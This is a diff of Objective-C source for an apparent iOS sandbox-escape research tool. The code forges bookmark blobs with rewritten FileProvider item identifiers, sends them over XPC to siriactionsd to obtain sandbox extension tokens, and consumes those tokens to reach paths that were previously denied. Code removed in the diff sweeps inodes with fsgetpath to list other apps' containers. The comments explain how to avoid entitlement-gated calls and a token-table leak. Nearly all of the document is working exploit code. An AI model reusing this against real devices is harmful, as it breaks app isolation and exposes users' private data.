-                  @"after": hd_status(path),
-                  @"resolvedPath": resolved ?: @"",
-                  @"error": xerr ?: @"no scope token in reply" };
-    }
-
-    NSString *cls = TokenClass(scope);
-    NSMutableData *z = [scope mutableCopy];
-    char nul = 0;
-    [z appendBytes:&nul length:1];
-    int64_t handle = sandbox_extension_consume((const char *)z.bytes);
-    L(@"  token class=%@ (%lu B), sandbox_extension_consume -> %lld", cls, (unsigned long)scope.length, handle);
-
-    NSDictionary *after = hd_status(path);
-    L(@"  AFTER  readable=%@ writable=%@ listable=%@ entries=%@",
-      after[@"readable"], after[@"writable"], after[@"listable"], after[@"entryCount"]);
-
-    BOOL gainedRead = (![before[@"listable"] boolValue] && [after[@"listable"] boolValue]) ||
-                      (![before[@"readable"] boolValue] && [after[@"readable"] boolValue]);
-    L(@"  >>> %@", gainedRead ? @"NEW ACCESS (was denied before the grant)"
-                              : @"already accessible before the grant — not a new win");
-
-    return @{ @"ok": @(handle > 0 || [after[@"listable"] boolValue] || [after[@"readable"] boolValue]),
-              @"stage": @"done",
-              @"resolvedPath": resolved ?: path,
-              @"tokenClass": cls,
-              @"tokenBytes": @(scope.length),
-              @"handle": @(handle),
-              @"gainedAccess": @(gainedRead),
-              @"tokenPreview": TokenPreview(scope),
-              @"before": before,
-              @"after": after };
-}
-
-
-
-
-NSDictionary *hd_identity(void) {
-    struct utsname u;
-    uname(&u);
-    NSOperatingSystemVersion v = [NSProcessInfo processInfo].operatingSystemVersion;
-    NSString *build = @"";
-    size_t len = 0;
-    if (sysctlbyname("kern.osversion", NULL, &len, NULL, 0) == 0 && len) {
-        char *b = malloc(len);
-        if (b && sysctlbyname("kern.osversion", b, &len, NULL, 0) == 0) build = @(b);
-        free(b);
-    }
-    return @{
-        @"machine": @(u.machine),
-        @"os": [NSString stringWithFormat:@"%ld.%ld.%ld", (long)v.majorVersion,
-                (long)v.minorVersion, (long)v.patchVersion],
-        @"build": build,
-        @"bundleID": [NSBundle mainBundle].bundleIdentifier ?: @"",
-        @"pid": @(getpid()),
-        @"uid": @(getuid()),
-    };
-}
-
-#pragma mark - synchronous bookmark resolution
-
-
-
-static BOOL ResolveOnceTimeoutOnProxy(id proxy, NSData *bm, NSString **outURL, NSData **outScope,
-                                       NSString **outErr, NSTimeInterval timeout) {
-    if (!proxy) { if (outErr) *outErr = @"no proxy"; return NO; }
-    __block NSString *url = nil, *err = nil;
-    __block NSData *scope = nil;
-    dispatch_semaphore_t sem = dispatch_semaphore_create(0);
-    [proxy resolveBookmarkData:bm completion:^(FPSandboxingURLWrapper *w, NSData *b, NSError *e) {
-        id wo = (id)w;
-        if (wo) {
-            @try {
-                scope = [wo valueForKey:@"scope"];
-                url = [[wo valueForKey:@"url"] path];
-            } @catch (NSException *ex) { err = ex.reason; }
-        }
-        if (e) err = [NSString stringWithFormat:@"%@ %ld %@", e.domain, (long)e.code,
-                      e.localizedDescription ?: @""];
-        dispatch_semaphore_signal(sem);
+    [gConn setRemoteObjectInterface:interface];
+    [gConn setInterruptionHandler:^{
+        atomic_store(&gInterrupted, true);
+        L(@"!! XPC connection interrupted");
     }];
-    if (dispatch_semaphore_wait(sem, dispatch_time(DISPATCH_TIME_NOW,
-            (int64_t)(timeout * NSEC_PER_SEC))) != 0) {
-        if (proxy == gProxy) DropConnection();
-        if (outErr) *outErr = [NSString stringWithFormat:@"no reply within %.2fs", timeout];
-        return NO;
-    }
-    if (outURL) *outURL = url;
-    if (outScope) *outScope = scope;
-    if (outErr) *outErr = err;
-    return scope.length > 0;
-}
+    [gConn setInvalidationHandler:^{
+        atomic_store(&gInvalidated, true);
+        L(@"!! XPC connection invalidated");
+    }];
+    [gConn resume];
 
-static BOOL ResolveOnceTimeout(NSData *bm, NSString **outURL, NSData **outScope,
-                               NSString **outErr, NSTimeInterval timeout) {
-    return ResolveOnceTimeoutOnProxy(gProxy, bm, outURL, outScope, outErr, timeout);
-}
+    SetLastXPCError(nil);
+    gProxy = [gConn remoteObjectProxyWithErrorHandler:^(NSError *error) {
+        NSString *detail = [NSString stringWithFormat:@"%@ %ld %@", error.domain,
+                            (long)error.code, error.localizedDescription ?: @""];
+        SetLastXPCError(detail);
+        L(@"XPC proxy error: %@", detail);
+        // The message could not be delivered, so the connection is no longer
+        // trustworthy: make the next call reconnect instead of reusing it.
+        atomic_store(&gInvalidated, true);
+        SignalPending();
+    }];
 
-static int64_t ConsumeScope(NSData *scope) {
-    if (!scope.length) return -1;
-    NSMutableData *z = [scope mutableCopy];
-    char nul = 0; [z appendBytes:&nul length:1];
-    return sandbox_extension_consume((const char *)z.bytes);
-}
-
-static NSData *BookmarkFor(NSString *path, NSString **outErr) {
-    NSError *e = nil;
-    NSData *bm = [[NSURL fileURLWithPath:path] bookmarkDataWithOptions:0
-                                       includingResourceValuesForKeys:nil
-                                                        relativeToURL:nil error:&e];
-    if (!bm.length && outErr)
-        *outErr = [NSString stringWithFormat:@"%@ %ld", e.domain, (long)e.code];
-    return bm;
+    // The daemon's control call (`getVoiceShortcutsWithCompletion:`) is gated by
+    // `com.apple.developer.siri` AND by Apple's own signing. A sideloaded build
+    // that merely carries the entitlement still gets 4097 and the connection is
+    // interrupted (siri=present in the session log, still interrupted), which
+    // then breaks `resolveBookmarkData:` — the ungated method WCLab relies on.
+    // So never make the control call; let the first real resolve decide whether
+    // the connection works.
+    [lock unlock];
+    L(@"connect: ready (skipped the gated control call)");
+    return @{ @"ok": @YES, @"stage": @"done", @"detail": @"connected" };
 }
 
 #pragma mark - bookmark blob structure
 
-static uint32_t BMRead32(NSData *d, NSUInteger off, BOOL *ok) {
-    if (off + 4 > d.length) { *ok = NO; return 0; }
-    uint32_t v = 0;
-    [d getBytes:&v range:NSMakeRange(off, 4)];
-    return OSSwapLittleToHostInt32(v);
+static uint32_t BMRead32(NSData *data, NSUInteger offset, BOOL *ok) {
+    if (offset + 4 > data.length) { *ok = NO; return 0; }
+    uint32_t value = 0;
+    [data getBytes:&value range:NSMakeRange(offset, 4)];
+    return OSSwapLittleToHostInt32(value);
 }
 
-#pragma mark - bookmark record lookup
-
-
-static uint32_t BMKeyOffset(NSData *bm, NSUInteger hdr, uint32_t key) {
+/// Record offset for a TOC key, or UINT32_MAX. Walks the whole TOC chain.
+static uint32_t BMKeyOffset(NSData *data, NSUInteger header, uint32_t key) {
     BOOL ok = YES;
-    uint32_t tocOff = BMRead32(bm, hdr, &ok);
+    uint32_t tocOffset = BMRead32(data, header, &ok);
     int guard = 0;
-    while (tocOff && ok && guard++ < 8) {
-        NSUInteger t = hdr + tocOff;
-        uint32_t next  = BMRead32(bm, t + 12, &ok);
-        uint32_t count = BMRead32(bm, t + 16, &ok);
+    while (tocOffset && ok && guard++ < 8) {
+        NSUInteger table = header + tocOffset;
+        uint32_t next = BMRead32(data, table + 12, &ok);
+        uint32_t count = BMRead32(data, table + 16, &ok);
         if (!ok || count > 256) break;
         for (uint32_t i = 0; i < count; i++) {
-            NSUInteger e = t + 20 + i * 12;
-            uint32_t k = BMRead32(bm, e, &ok);
-            uint32_t o = BMRead32(bm, e + 4, &ok);
+            NSUInteger entry = table + 20 + i * 12;
+            uint32_t entryKey = BMRead32(data, entry, &ok);
+            uint32_t entryOffset = BMRead32(data, entry + 4, &ok);
             if (!ok) break;
-            if (k == key) return o;
+            if (entryKey == key) return entryOffset;
         }
-        tocOff = next;
+        tocOffset = next;
     }
     return UINT32_MAX;
 }
 
-#pragma mark - bookmark serializer
-
-
-
-static uint32_t BMEmit(NSData *src, NSUInteger hdr, uint32_t oldOff,
-                       NSMutableData *body, NSMutableDictionary *memo,
-                       uint32_t leafOldOff, NSData *leafReplacement,
-                       uint32_t leafType, BOOL *bad);
-
-
-static uint32_t BMAppend(NSMutableData *body, uint32_t type, const void *data, uint32_t len) {
-    while (body.length % 4) { uint8_t z = 0; [body appendBytes:&z length:1]; }
-    uint32_t off = (uint32_t)body.length;
-    uint32_t l = OSSwapHostToLittleInt32(len), t = OSSwapHostToLittleInt32(type);
-    [body appendBytes:&l length:4];
-    [body appendBytes:&t length:4];
-    if (len) [body appendBytes:data length:len];
-    while (body.length % 4) { uint8_t z = 0; [body appendBytes:&z length:1]; }
-    return off;
+/// Appends one record and returns its new offset (relative to the header).
+static uint32_t BMAppend(NSMutableData *body, uint32_t type, const void *bytes, uint32_t length) {
+    while (body.length % 4) {
+        uint8_t zero = 0;
+        [body appendBytes:&zero length:1];
+    }
+    uint32_t offset = (uint32_t)body.length;
+    uint32_t lengthLE = OSSwapHostToLittleInt32(length);
+    uint32_t typeLE = OSSwapHostToLittleInt32(type);
+    [body appendBytes:&lengthLE length:4];
+    [body appendBytes:&typeLE length:4];
+    if (length) [body appendBytes:bytes length:length];
+    while (body.length % 4) {
+        uint8_t zero = 0;
+        [body appendBytes:&zero length:1];
+    }
+    return offset;
 }
 
-static uint32_t BMEmit(NSData *src, NSUInteger hdr, uint32_t oldOff,
+/// Re-serializes a bookmark, preserving its header and TOC chain. Array records
+/// (0x0601) hold child offsets, so children are emitted first and the offsets
+/// rewritten.
+static uint32_t BMEmit(NSData *source, NSUInteger header, uint32_t oldOffset,
                        NSMutableData *body, NSMutableDictionary *memo,
-                       uint32_t leafOldOff, NSData *leafReplacement,
+                       uint32_t leafOldOffset, NSData *leafReplacement,
                        uint32_t leafType, BOOL *bad) {
     if (*bad) return 0;
-
-
-    if (oldOff == leafOldOff && leafReplacement) {
+    // The leaf is emitted fresh, at its new length, and must not be memoised
+    // against the old offset in case the same string record is shared.
+    if (oldOffset == leafOldOffset && leafReplacement) {
         return BMAppend(body, leafType, leafReplacement.bytes, (uint32_t)leafReplacement.length);
     }
-    NSNumber *seen = memo[@(oldOff)];
+    NSNumber *seen = memo[@(oldOffset)];
     if (seen) return seen.unsignedIntValue;
 
     BOOL ok = YES;
-    NSUInteger base = hdr + oldOff;
-    uint32_t len  = BMRead32(src, base, &ok);
-    uint32_t type = BMRead32(src, base + 4, &ok);
-    if (!ok || base + 8 + len > src.length) { *bad = YES; return 0; }
+    NSUInteger base = header + oldOffset;
+    uint32_t length = BMRead32(source, base, &ok);
+    uint32_t type = BMRead32(source, base + 4, &ok);
+    if (!ok || base + 8 + length > source.length) { *bad = YES; return 0; }
 
-    uint32_t newOff;
+    uint32_t newOffset;
     if (type == 0x0601) {
         NSMutableArray *children = [NSMutableArray array];
-        for (uint32_t i = 0; i + 4 <= len; i += 4) {
-            uint32_t c = BMRead32(src, base + 8 + i, &ok);
+        for (uint32_t i = 0; i + 4 <= length; i += 4) {
+            uint32_t child = BMRead32(source, base + 8 + i, &ok);
             if (!ok) { *bad = YES; return 0; }
-            [children addObject:@(BMEmit(src, hdr, c, body, memo, leafOldOff, leafReplacement,
-                                        leafType, bad))];
+            [children addObject:@(BMEmit(source, header, child, body, memo,
+                                         leafOldOffset, leafReplacement, leafType, bad))];
             if (*bad) return 0;
         }
-        NSMutableData *offs = [NSMutableData data];
-        for (NSNumber *n in children) {
-            uint32_t v = OSSwapHostToLittleInt32(n.unsignedIntValue);
-            [offs appendBytes:&v length:4];
+        NSMutableData *offsets = [NSMutableData data];
+        for (NSNumber *number in children) {
+            uint32_t value = OSSwapHostToLittleInt32(number.unsignedIntValue);
+            [offsets appendBytes:&value length:4];
         }
-        newOff = BMAppend(body, 0x0601, offs.bytes, (uint32_t)offs.length);
+        newOffset = BMAppend(body, 0x0601, offsets.bytes, (uint32_t)offsets.length);
     } else {
-        newOff = BMAppend(body, type, (const uint8_t *)src.bytes + base + 8, len);
+        newOffset = BMAppend(body, type, (const uint8_t *)source.bytes + base + 8, length);
     }
-    memo[@(oldOff)] = @(newOff);
-    return newOff;
+    memo[@(oldOffset)] = @(newOffset);
+    return newOffset;
 }
 
-#pragma mark - the FileProvider item identifier (bookmark key 0x2070)
-
-
-static NSData *BMRecordFor(NSData *bm, uint32_t key, uint32_t *outType) {
+/// Raw bytes of the record a TOC key points at, with its type. Nil when the key
+/// is absent.
+static NSData *BMRecordFor(NSData *bookmark, uint32_t key, uint32_t *outType) {
     BOOL ok = YES;
-    uint32_t hdr = BMRead32(bm, 12, &ok);
+    uint32_t header = BMRead32(bookmark, 12, &ok);
     if (!ok) return nil;
-    uint32_t off = BMKeyOffset(bm, hdr, key);
-    if (off == UINT32_MAX) return nil;
-    NSUInteger base = hdr + off;
-    uint32_t len  = BMRead32(bm, base, &ok);
-    uint32_t type = BMRead32(bm, base + 4, &ok);
-    if (!ok || base + 8 + len > bm.length) return nil;
+    uint32_t offset = BMKeyOffset(bookmark, header, key);
+    if (offset == UINT32_MAX) return nil;
+    NSUInteger base = header + offset;
+    uint32_t length = BMRead32(bookmark, base, &ok);
+    uint32_t type = BMRead32(bookmark, base + 4, &ok);
+    if (!ok || base + 8 + length > bookmark.length) return nil;
     if (outType) *outType = type;
-    return [bm subdataWithRange:NSMakeRange(base + 8, len)];
+    return [bookmark subdataWithRange:NSMakeRange(base + 8, length)];
 }
 
-
-
-static NSData *RebuildWithKey(NSData *src, uint32_t key, NSData *newRec,
-                              uint32_t newType, BOOL drop, NSString **err) {
+/// Full rebuild replacing ONE TOC key's record wholesale (any length/type).
+static NSData *RebuildWithKey(NSData *source, uint32_t key, NSData *newRecord,
+                              uint32_t newType, BOOL drop, NSString **error) {
     BOOL ok = YES;
-    uint32_t hdr = BMRead32(src, 12, &ok);
-    if (!ok || hdr < 16 || hdr > src.length) { if (err) *err = @"bad header"; return nil; }
-    uint32_t targetOff = BMKeyOffset(src, hdr, key);
-    if (targetOff == UINT32_MAX && drop) {
-        if (err) *err = [NSString stringWithFormat:@"key 0x%04x absent", key];
+    uint32_t header = BMRead32(source, 12, &ok);
+    if (!ok || header < 16 || header > source.length) {
+        if (error) *error = @"bad bookmark header";
+        return nil;
+    }
+    uint32_t targetOffset = BMKeyOffset(source, header, key);
+    if (targetOffset == UINT32_MAX && drop) {
+        if (error) *error = [NSString stringWithFormat:@"key 0x%04x is absent", key];
         return nil;
     }
 
-    NSMutableArray *tocIDs = [NSMutableArray array], *tocEntries = [NSMutableArray array];
-    uint32_t tocOff = BMRead32(src, hdr, &ok);
+    NSMutableArray *tocIDs = [NSMutableArray array];
+    NSMutableArray *tocEntries = [NSMutableArray array];
+    uint32_t tocOffset = BMRead32(source, header, &ok);
     int guard = 0;
-    while (tocOff && ok && guard++ < 8) {
-        NSUInteger t = hdr + tocOff;
-        uint32_t tid = BMRead32(src, t + 8, &ok), next = BMRead32(src, t + 12, &ok);
-        uint32_t count = BMRead32(src, t + 16, &ok);
-        if (!ok || count > 256) { if (err) *err = @"bad TOC"; return nil; }
-        NSMutableArray *ents = [NSMutableArray array];
-        for (uint32_t i = 0; i < count; i++) {
-            NSUInteger e = t + 20 + i * 12;
-            uint32_t k = BMRead32(src, e, &ok), o = BMRead32(src, e + 4, &ok);
-            if (!ok) { if (err) *err = @"bad TOC entry"; return nil; }
-            if (drop && k == key) continue;
-            [ents addObject:@[@(k), @(o)]];
+    while (tocOffset && ok && guard++ < 8) {
+        NSUInteger table = header + tocOffset;
+        uint32_t tableID = BMRead32(source, table + 8, &ok);
+        uint32_t next = BMRead32(source, table + 12, &ok);
+        uint32_t count = BMRead32(source, table + 16, &ok);
+        if (!ok || count > 256) {
+            if (error) *error = @"bad TOC";
+            return nil;
         }
-        [tocIDs addObject:@(tid)];
-        [tocEntries addObject:ents];
-        tocOff = next;
+        NSMutableArray *entries = [NSMutableArray array];
+        for (uint32_t i = 0; i < count; i++) {
+            NSUInteger entry = table + 20 + i * 12;
+            uint32_t entryKey = BMRead32(source, entry, &ok);
+            uint32_t entryOffset = BMRead32(source, entry + 4, &ok);
+            if (!ok) {
+                if (error) *error = @"bad TOC entry";
+                return nil;
+            }
+            if (drop && entryKey == key) continue;
+            [entries addObject:@[@(entryKey), @(entryOffset)]];
+        }
+        [tocIDs addObject:@(tableID)];
+        [tocEntries addObject:entries];
+        tocOffset = next;
     }
-    if (!tocIDs.count) { if (err) *err = @"no TOC"; return nil; }
-    if (targetOff == UINT32_MAX && newRec) {
+    if (!tocIDs.count) {
+        if (error) *error = @"no TOC";
+        return nil;
+    }
+    if (targetOffset == UINT32_MAX && newRecord) {
         NSMutableArray *primary = tocEntries[0];
-        if (primary.count >= 256) { if (err) *err = @"primary TOC full"; return nil; }
+        if (primary.count >= 256) {
+            if (error) *error = @"primary TOC is full";
+            return nil;
+        }
         [primary addObject:@[@(key), @(UINT32_MAX)]];
     }
 
@@ -796,594 +539,511 @@ static NSData *RebuildWithKey(NSData *src, uint32_t key, NSData *newRec,
     NSMutableDictionary *memo = [NSMutableDictionary dictionary];
     BOOL bad = NO;
     NSMutableArray *newEntries = [NSMutableArray array];
-    for (NSArray *ents in tocEntries) {
-        NSMutableArray *ne = [NSMutableArray array];
-        for (NSArray *kv in ents) {
-            uint32_t k = [kv[0] unsignedIntValue], o = [kv[1] unsignedIntValue];
-            uint32_t n = BMEmit(src, hdr, o, body, memo,
-                                newRec ? targetOff : UINT32_MAX, newRec, newType, &bad);
-            if (bad) { if (err) *err = @"record walk failed"; return nil; }
-            [ne addObject:@[@(k), @(n)]];
+    for (NSArray *entries in tocEntries) {
+        NSMutableArray *rewritten = [NSMutableArray array];
+        for (NSArray *pair in entries) {
+            uint32_t entryKey = [pair[0] unsignedIntValue];
+            uint32_t entryOffset = [pair[1] unsignedIntValue];
+            uint32_t newOffset = BMEmit(source, header, entryOffset, body, memo,
+                                        newRecord ? targetOffset : UINT32_MAX,
+                                        newRecord, newType, &bad);
+            if (bad) {
+                if (error) *error = @"record walk failed";
+                return nil;
+            }
+            [rewritten addObject:@[@(entryKey), @(newOffset)]];
         }
-        [newEntries addObject:ne];
+        [newEntries addObject:rewritten];
     }
 
     NSMutableArray *tocOffsets = [NSMutableArray array];
     for (NSUInteger i = 0; i < newEntries.count; i++) {
-        while (body.length % 4) { uint8_t z = 0; [body appendBytes:&z length:1]; }
+        while (body.length % 4) {
+            uint8_t pad = 0;
+            [body appendBytes:&pad length:1];
+        }
         [tocOffsets addObject:@(body.length)];
-        NSArray *ne = newEntries[i];
-        uint32_t count = (uint32_t)ne.count, size = 20 + count * 12 - 8;
-        uint32_t magic = 0xfffffffe, tid = [tocIDs[i] unsignedIntValue], next = 0, v;
-        v = OSSwapHostToLittleInt32(size);  [body appendBytes:&v length:4];
-        v = OSSwapHostToLittleInt32(magic); [body appendBytes:&v length:4];
-        v = OSSwapHostToLittleInt32(tid);   [body appendBytes:&v length:4];
-        v = OSSwapHostToLittleInt32(next);  [body appendBytes:&v length:4];
-        v = OSSwapHostToLittleInt32(count); [body appendBytes:&v length:4];
-        for (NSArray *kv in ne) {
-            v = OSSwapHostToLittleInt32([kv[0] unsignedIntValue]); [body appendBytes:&v length:4];
-            v = OSSwapHostToLittleInt32([kv[1] unsignedIntValue]); [body appendBytes:&v length:4];
-            v = 0; [body appendBytes:&v length:4];
+        NSArray *entries = newEntries[i];
+        uint32_t count = (uint32_t)entries.count;
+        uint32_t size = 20 + count * 12 - 8;
+        uint32_t magic = 0xfffffffe;
+        uint32_t tableID = [tocIDs[i] unsignedIntValue];
+        uint32_t next = 0;
+        uint32_t value;
+        value = OSSwapHostToLittleInt32(size);   [body appendBytes:&value length:4];
+        value = OSSwapHostToLittleInt32(magic);  [body appendBytes:&value length:4];
+        value = OSSwapHostToLittleInt32(tableID);[body appendBytes:&value length:4];
+        value = OSSwapHostToLittleInt32(next);   [body appendBytes:&value length:4];
+        value = OSSwapHostToLittleInt32(count);  [body appendBytes:&value length:4];
+        for (NSArray *pair in entries) {
+            value = OSSwapHostToLittleInt32([pair[0] unsignedIntValue]);
+            [body appendBytes:&value length:4];
+            value = OSSwapHostToLittleInt32([pair[1] unsignedIntValue]);
+            [body appendBytes:&value length:4];
+            value = 0;
+            [body appendBytes:&value length:4];
         }
     }
     for (NSUInteger i = 0; i + 1 < tocOffsets.count; i++) {
-        uint32_t nextOff = OSSwapHostToLittleInt32([tocOffsets[i + 1] unsignedIntValue]);
+        uint32_t nextOffset = OSSwapHostToLittleInt32([tocOffsets[i + 1] unsignedIntValue]);
         [body replaceBytesInRange:NSMakeRange([tocOffsets[i] unsignedIntValue] + 12, 4)
-                        withBytes:&nextOff length:4];
+                        withBytes:&nextOffset length:4];
     }
     uint32_t firstTOC = OSSwapHostToLittleInt32([tocOffsets[0] unsignedIntValue]);
     [body replaceBytesInRange:NSMakeRange(0, 4) withBytes:&firstTOC length:4];
 
-    NSMutableData *outBM = [NSMutableData dataWithBytes:src.bytes length:hdr];
-    [outBM appendData:body];
-    uint32_t total = OSSwapHostToLittleInt32((uint32_t)outBM.length);
-    [outBM replaceBytesInRange:NSMakeRange(4, 4) withBytes:&total length:4];
-    return outBM;
+    NSMutableData *output = [NSMutableData dataWithBytes:source.bytes length:header];
+    [output appendData:body];
+    uint32_t total = OSSwapHostToLittleInt32((uint32_t)output.length);
+    [output replaceBytesInRange:NSMakeRange(4, 4) withBytes:&total length:4];
+    return output;
 }
-
-// Send bookmarks without their embedded sandbox extension (keys 0xf080/0xf081).
-// Several iOS versions make siriactionsd leak the received extension instead
-// of resolving the (forged) FileProvider item; after a couple hundred grants
-// the sandbox extension table fills up and every later grant is refused.
-// Reference: WQFiles wq_bm_without_extensions().
-static NSData *BMWithoutExtensions(NSData *src) {
-    if (!src.length) return src;
-    BOOL ok = YES;
-    uint32_t hdr = BMRead32(src, 12, &ok);
-    if (!ok || hdr < 16 || hdr > src.length) return src;
-    if (BMKeyOffset(src, hdr, 0xf080) == UINT32_MAX &&
-        BMKeyOffset(src, hdr, 0xf081) == UINT32_MAX) return src;
-
-    NSMutableArray *tocIDs = [NSMutableArray array];
-    NSMutableArray *tocEntries = [NSMutableArray array];
-    uint32_t tocOff = BMRead32(src, hdr, &ok);
-    int guard = 0;
-    while (tocOff && ok && guard++ < 8) {
-        NSUInteger t = hdr + tocOff;
-        uint32_t tid = BMRead32(src, t + 8, &ok), next = BMRead32(src, t + 12, &ok);
-        uint32_t count = BMRead32(src, t + 16, &ok);
-        if (!ok || count > 256) return src;
-        NSMutableArray *ents = [NSMutableArray array];
-        for (uint32_t i = 0; i < count; i++) {
-            NSUInteger e = t + 20 + i * 12;
-            uint32_t k = BMRead32(src, e, &ok), o = BMRead32(src, e + 4, &ok);
-            if (!ok) return src;
-            if (k == 0xf080 || k == 0xf081) continue;
-            [ents addObject:@[@(k), @(o)]];
-        }
-        [tocIDs addObject:@(tid)];
-        [tocEntries addObject:ents];
-        tocOff = next;
-    }
-    if (!tocIDs.count) return src;
-
-    NSMutableData *body = [NSMutableData data];
-    uint32_t zero = 0;
-    [body appendBytes:&zero length:4];
-    NSMutableDictionary *memo = [NSMutableDictionary dictionary];
-    BOOL bad = NO;
-    NSMutableArray *newEntries = [NSMutableArray array];
-    for (NSArray *ents in tocEntries) {
-        NSMutableArray *ne = [NSMutableArray array];
-        for (NSArray *kv in ents) {
-            uint32_t n = BMEmit(src, hdr, [kv[1] unsignedIntValue], body, memo,
-                                UINT32_MAX, nil, 0, &bad);
-            if (bad) return src;
-            [ne addObject:@[kv[0], @(n)]];
-        }
-        [newEntries addObject:ne];
-    }
-
-    NSMutableArray *tocOffsets = [NSMutableArray array];
-    for (NSUInteger i = 0; i < newEntries.count; i++) {
-        while (body.length % 4) { uint8_t z = 0; [body appendBytes:&z length:1]; }
-        [tocOffsets addObject:@(body.length)];
-        NSArray *ne = newEntries[i];
-        uint32_t count = (uint32_t)ne.count, size = 20 + count * 12 - 8;
-        uint32_t magic = 0xfffffffe, tid = [tocIDs[i] unsignedIntValue], next = 0, v;
-        v = OSSwapHostToLittleInt32(size);  [body appendBytes:&v length:4];
-        v = OSSwapHostToLittleInt32(magic); [body appendBytes:&v length:4];
-        v = OSSwapHostToLittleInt32(tid);   [body appendBytes:&v length:4];
-        v = OSSwapHostToLittleInt32(next);  [body appendBytes:&v length:4];
-        v = OSSwapHostToLittleInt32(count); [body appendBytes:&v length:4];
-        for (NSArray *kv in ne) {
-            v = OSSwapHostToLittleInt32([kv[0] unsignedIntValue]); [body appendBytes:&v length:4];
-            v = OSSwapHostToLittleInt32([kv[1] unsignedIntValue]); [body appendBytes:&v length:4];
-            v = 0; [body appendBytes:&v length:4];
-        }
-    }
-    for (NSUInteger i = 0; i + 1 < tocOffsets.count; i++) {
-        uint32_t nextOff = OSSwapHostToLittleInt32([tocOffsets[i + 1] unsignedIntValue]);
-        [body replaceBytesInRange:NSMakeRange([tocOffsets[i] unsignedIntValue] + 12, 4)
-                        withBytes:&nextOff length:4];
-    }
-    uint32_t firstTOC = OSSwapHostToLittleInt32([tocOffsets[0] unsignedIntValue]);
-    [body replaceBytesInRange:NSMakeRange(0, 4) withBytes:&firstTOC length:4];
-
-    NSMutableData *out = [NSMutableData dataWithBytes:src.bytes length:hdr];
-    [out appendData:body];
-    uint32_t total = OSSwapHostToLittleInt32((uint32_t)out.length);
-    [out replaceBytesInRange:NSMakeRange(4, 4) withBytes:&total length:4];
-    return out;
-}
-
-
-
-
-
-
-
-
 
 static NSString *FPIDMake(NSString *blob, NSString *provider, NSString *domain, NSString *item) {
     return [NSString stringWithFormat:@"fp:/%@/%@/%@/%@", blob, provider, domain, item];
 }
 
-#pragma mark - fsgetpath
-
-#include <sys/syscall.h>
-#include <sys/mount.h>
-
-#ifndef SYS_fsgetpath
-#define SYS_fsgetpath 557
-#endif
-
-
-static long FsGetPath(char *buf, size_t len, fsid_t fsid, uint64_t objid) {
-    return syscall(SYS_fsgetpath, buf, len, &fsid, objid);
+/// Reads the issued extension class straight out of the token. read-write is
+/// checked FIRST because "read" is a prefix of "read-write".
+static NSString *TokenClass(NSData *token) {
+    if (!token.length) return @"none";
+    NSString *text = [[NSString alloc] initWithData:token encoding:NSASCIIStringEncoding];
+    if (!text) return @"binary";
+    if ([text containsString:@"com.apple.app-sandbox.read-write"]) return @"read-write";
+    if ([text containsString:@"com.apple.app-sandbox.read"])       return @"read";
+    if ([text containsString:@"com.apple.security.exception"])      return @"exception";
+    return @"unknown";
 }
 
-#pragma mark - inode sweep as a capability
+#pragma mark - bookmark resolution
 
-static NSArray<NSDictionary *> *gSweep = nil;
-
-static NSLock *SweepLock(void) {
-    static NSLock *lock;
-    static dispatch_once_t once;
-    dispatch_once(&once, ^{ lock = [NSLock new]; });
-    return lock;
-}
-
-static NSArray<NSDictionary *> *SweepSnapshot(void) {
-    NSLock *lock = SweepLock();
-    [lock lock];
-    NSArray<NSDictionary *> *snapshot = gSweep;
-    [lock unlock];
-    return snapshot;
-}
-
-NSDictionary *hd_inode_sweep(unsigned long long maxInodes, double seconds) {
-    struct statfs sfs;
-    if (statfs("/private/var/mobile", &sfs) != 0)
-        return @{ @"tried": @0, @"resolved": @0, @"hidden": @0, @"elapsed": @0,
-                  @"categories": @[], @"paths": @[] };
-    fsid_t fsid = sfs.f_fsid;
-    NSString *ourContainer = [[[NSSearchPathForDirectoriesInDomains(
-        NSDocumentDirectory, NSUserDomainMask, YES) firstObject]
-        stringByDeletingLastPathComponent] copy];
-
-    NSMutableArray<NSDictionary *> *paths = [NSMutableArray array];
-    NSDate *t0 = [NSDate date];
-    unsigned long long tried = 0, resolved = 0, hidden = 0;
-    char buf[PATH_MAX];
-
-
-    NSMutableDictionary *cats = [NSMutableDictionary dictionary];
-    void (^bump)(NSString *, BOOL, NSString *) = ^(NSString *cat, BOOL isHidden, NSString *p) {
-        NSMutableArray *c = cats[cat];
-        if (!c) { c = [NSMutableArray arrayWithObjects:@0, @0, [NSMutableArray array], nil]; cats[cat] = c; }
-        c[0] = @([c[0] unsignedLongLongValue] + 1);
-        if (isHidden) {
-            c[1] = @([c[1] unsignedLongLongValue] + 1);
-            NSMutableArray *samples = c[2];
-            if (samples.count < 8) [samples addObject:p];
-        }
-    };
-
-    for (unsigned long long ino = 1; ino <= maxInodes; ino++) {
-        if (-[t0 timeIntervalSinceNow] > seconds) break;
-        tried++;
-        if (FsGetPath(buf, sizeof(buf), fsid, ino) < 0) continue;
-        resolved++;
-        NSString *p = @(buf);
-        if (!p) continue;
-        struct stat st;
-        BOOL accessible = (lstat(p.fileSystemRepresentation, &st) == 0);
-        if (!accessible) hidden++;
-
-        NSString *cat;
-        if (ourContainer.length && [p hasPrefix:ourContainer]) {
-            cat = @"our own container";
-        } else if ([p hasPrefix:@"/private/var/mobile/Containers/Data/Application/"]) {
-            cat = @"other apps' data containers";
-        } else if ([p hasPrefix:@"/private/var/mobile/Containers/Shared/AppGroup/"]) {
-            cat = @"app groups";
-        } else if ([p hasPrefix:@"/private/var/mobile/Containers/Data/PluginKitPlugin/"]) {
-            cat = @"app extensions";
-        } else if ([p hasPrefix:@"/private/var/mobile/Library/"]) {
-            cat = @"user Library";
-        } else if ([p hasPrefix:@"/private/var/mobile/Media/"]) {
-            cat = @"user Media";
-        } else {
-            cat = @"other";
-        }
-        bump(cat, !accessible, p);
-
-        [paths addObject:@{ @"ino": @(ino), @"path": p, @"accessible": @(accessible) }];
-    }
-
-    NSMutableArray *catsOut = [NSMutableArray array];
-    for (NSString *k in [cats.allKeys sortedArrayUsingComparator:^NSComparisonResult(NSString *a, NSString *b) {
-        return [cats[b][0] compare:cats[a][0]];
-    }]) {
-        NSArray *c = cats[k];
-        [catsOut addObject:@{ @"name": k, @"total": c[0], @"hidden": c[1], @"samples": c[2] }];
-    }
-
-    double el = -[t0 timeIntervalSinceNow];
-    L(@"inode sweep: %llu tried, %llu resolved, %llu hidden, %.2fs", tried, resolved, hidden, el);
-    for (NSDictionary *c in catsOut)
-        L(@"   %-32s total %@  hidden %@", [c[@"name"] UTF8String], c[@"total"], c[@"hidden"]);
-
-    NSArray<NSDictionary *> *completed = [paths copy];
-    NSLock *lock = SweepLock();
-    [lock lock];
